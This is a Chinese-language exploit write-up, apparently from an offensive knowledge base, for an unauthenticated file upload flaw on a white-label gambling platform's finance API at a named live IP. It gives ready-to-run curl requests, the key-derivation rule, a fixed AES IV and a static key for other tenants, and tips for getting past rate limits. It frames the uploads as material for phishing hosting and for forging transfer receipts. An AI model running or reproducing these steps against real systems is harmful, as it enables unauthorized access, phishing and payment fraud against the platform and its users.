@@ -1,0 +1,150 @@
+# siteCode 3316（78.com 白标盘）/hall/api/finance/certify/uploadpay：匿名临时账号 token 即可写租户 OSS pay/ 并回免签公网直链
+
+## 0. 结论
+
+3316 网关的财务凭证上传口 `POST /hall/api/finance/certify/uploadpay` 不校验账号类型与权限，
+只认 `siteCode` / `currency` / `token` / `x-object-id`（+ `key`）几个头。
+把 `getSysInfo` 对**所有匿名访客**下发的固定临时账号 token（`registermode=3`，临时/试玩账号模式）原样带上，
+multipart 字段 `uploadfile` 传任意图片（服务端只按图片魔数收），即返回 `code=1` 并给出
+`https://<tenant>-3316-ppp.oss-accelerate.aliyuncs.com/pay/<md5>.png` 免签公网直链；
+匿名 GET 该链 200 / `image/png`。
+
+要点：
+- 「需要 token」≠「需要凭据」——token 是站点匿名下发的固定值，任何零凭据访问者都能取到。
+- 同 token 打同组其它 finance 写面（`offlineOrderV3` / `cashV3` / `bindCrypto`）均回 `41050 账号无权限`
+  → 说明不是整体放行，而是 **uploadpay 这条路由单独缺账号类型门禁**。
+- 影响面定为 medium：平台品牌 OSS 域上的公开图床（存储/流量成本 + 钓鱼素材托管），
+  且该上传面可为后续 `transferConfirm` 伪造转账凭证提供素材；
+  但 3316 的建单面对试玩号已封死（`offlineOrderV3` 41050），所以没能闭环成资金动作。
+
+## 1. 前置条件
+
+| 项 | 要求 |
+|---|---|
+| 网关 | `/hall/api` 可达（本例源站 IP 直连 `https://153.43.178.161`；同池落地域名/CDN 亦可） |
+| 站点头 | `siteCode: 3316` + `currency: USDT`（该租户启用币种，缺一会 41000/410099） |
+| 身份 | 无需登录、无 Cookie；token 由第 2 步匿名获取 |
+| 请求体 | `multipart/form-data`，字段名必须是 `uploadfile`；**不要**带 `x-data-mode`，**不要**用 JSON `Content-Type` |
+| 出口 | 本机有系统代理时加 `--noproxy '*'` / requests `trust_env=False`，否则代理页会造成假 200 |
+
+## 2. 第 1 步：匿名取临时账号 token
+
+```
+GET /hall/api/gohal/getSysInfo?os_type=4 HTTP/1.1
+Host: <HOST>
+siteCode: 3316
+currency: USDT
+```
+
+```bash
+curl -sk --noproxy '*' -H 'siteCode: 3316' -H 'currency: USDT' \
+  'https://153.43.178.161/hall/api/gohal/getSysInfo?os_type=4'
+```
+
+回显（本例 200 / 8467B，token 已脱敏）：
+
+```json
+{"code":1, ..., "data": {"token": "<ANON_TEMP_TOKEN>", "registermode": 3, "enable_club": 1, ...}}
+```
+
+- `registermode=3` = 临时/试玩账号模式；该 token 对每个匿名访客都一样，等于零凭据。
+- 同时取该访客 uid（本例 `825948717`），后续 `x-object-id` 与 `key` 都要用。
+
+## 3. 第 2 步：上传图片到 pay/
+
+派生规则：
+- `key` 头 = `md5(token + uid)` 的前 16 位
+- `x-object-id` 头 = `{"uid":"<uid>"}`（JSON 串）
+
+```
+POST /hall/api/finance/certify/uploadpay HTTP/1.1
+Host: <HOST>
+siteCode: 3316
+currency: USDT
+x-version: 9
+token: <ANON_TEMP_TOKEN>
+x-object-id: {"uid":"825948717"}
+key: <md5(token+uid)[:16]>
+Content-Type: multipart/form-data; boundary=B
+
+--B
+Content-Disposition: form-data; name="uploadfile"; filename="a.png"
+Content-Type: image/png
+
+<1x1 PNG 70 字节>
+--B--
+```
+
+```bash
+curl -sk --noproxy '*' --http1.1 \
+  -H 'siteCode: 3316' -H 'currency: USDT' -H 'x-version: 9' \
+  -H 'token: <ANON_TEMP_TOKEN>' -H 'x-object-id: {"uid":"825948717"}' \
+  -H 'key: <md5(token+uid)[:16]>' \
+  -F 'uploadfile=@a.png;type=image/png;filename=a.png' \
+  https://153.43.178.161/hall/api/finance/certify/uploadpay
+```
+
+回显：HTTP 200，**响应体是 base64 密文**（本例 512B），不是明文 JSON。
+
+## 4. 第 3 步：解密响应
+
+- 算法：AES-128-CBC，PKCS7
+- IV：固定 `5421698523412578`
+- key：由会话 key 派生（前端实现为 `k1f(sk)`，输出 16 字节 ASCII）
+
+明文示例（对象名已截断）：
+
+```json
+{"code":1,"msg":"返回成功","data":{
+  "fileName":"<md5>.png",
+  "fileSize":70,
+  "serverDir":"pay/<md5>.png",
+  "successLinks":["https://pu1jqw-3316-ppp.oss-accelerate.aliyuncs.com/pay/<md5>.png"]
+}}
+```
+
+注意：1387 / 1863 等租户该接口是明文 multipart + 静态 key `9280d8e388259b22`（见知识库 id=626 §5），
+3316 这里是 token 化 + 会话派生 key 的形态。**按实际回显判断，不要照搬 key。**
+
+## 5. 第 4 步：验免签公网可读（关键判据，不能跳过）
+
+```bash
+curl -sk --noproxy '*' 'https://pu1jqw-3316-ppp.oss-accelerate.aliyuncs.com/pay/<md5>.png'
+```
+
+预期：HTTP 200，`Content-Type: image/png`，无签名参数、无 Cookie、无 Referer。
+
+## 6. 负向对照（证明是「该路由独缺门禁」而非整体放行）
+
+同 token、同头，改打同组 finance 写面：
+
+| 端点 | 回显 |
+|---|---|
+| `POST /hall/api/finance/pay/offlineOrderV3` | 200 / 95B `{"errorCode":41050,"code":0,"msg":"您的账号无权限，请联系客服"}` |
+| `POST /hall/api/finance/certify/cashV3` | 200 / ~95B `41050` |
+| `POST /hall/api/finance/certify/bindCrypto` | 200 / ~98B `41050`（试玩账号无权限） |
+
+含义：临时账号/试玩号在这些写面上是被账号类型门禁挡住的，唯独 `uploadpay` 没有做同类校验。
+
+## 7. 常见失败原因
+
+1. 不带 `token` / `x-object-id` / `key` → 3316 上「纯零头」上传不成立（这点与 626 里 claim 面不同），必须走第 2 步取 token。
+2. 带了 `x-data-mode` 或用 JSON `Content-Type` → 服务端走信封解析，multipart 报错。
+3. `key` 未按 `md5(token+uid)` 取前 16 位 → 门禁/解析失败。
+4. 手写 multipart 缺 boundary → 414/400 假阴性，改用 `curl -F` 或 requests `files=`。
+5. 小图被判 417：尺寸门限按租户配置，3316 接受 70B 的 1x1 PNG，别处（1387 的 customer 口）会 417 —— 换真 PNG 再试。
+6. 同一出口连续上传约 5 次后全量转 402 限速 → 换出口/等待，别判定已修复。
+7. 回显 200 但正文是 HTML → 走了本机代理，加 `--noproxy '*'`。
+
+## 8. 边界与影响
+
+- 服务端只按图片魔数收（真实图片解码 + 扩展名白名单），落库名服务端生成（无路径穿越），对象强制
+  `Content-Disposition: attachment` → **不构成 RCE、任意文件写入或同源存储型 XSS**。
+- 真实影响：平台自有品牌 OSS 域上的公开图床（无限写入 + 免签公网读回），可用于钓鱼素材托管、
+  规避域名信誉拦截；上传产物是 `transferConfirm` 转账凭证所需的图片素材。
+- 3316 上未闭环成资金动作：`offlineOrderV3` 等建单/确认面对该临时账号一律 41050。
+  想推进到「伪造转账凭证」需另找能建单的账号面（见 id=700 transferConfirm 条目）。
+- 与 id=626 的关系：626 是集群级零鉴权上传总闸（claim/feedback/pay/KYC 四分区 + `siteCode` 跨租户枚举）；
+  本条是 3316 `pay/` 分面的 token 化请求形态 + 同组写面负向对照，两者互补。
+- 修复要点：`uploadpay` 应与同组其它 finance 写面一样校验账号类型/权限，且 `siteCode` 必须服务端
+  与会话或来源站点绑定，不能只当请求头参数使用。
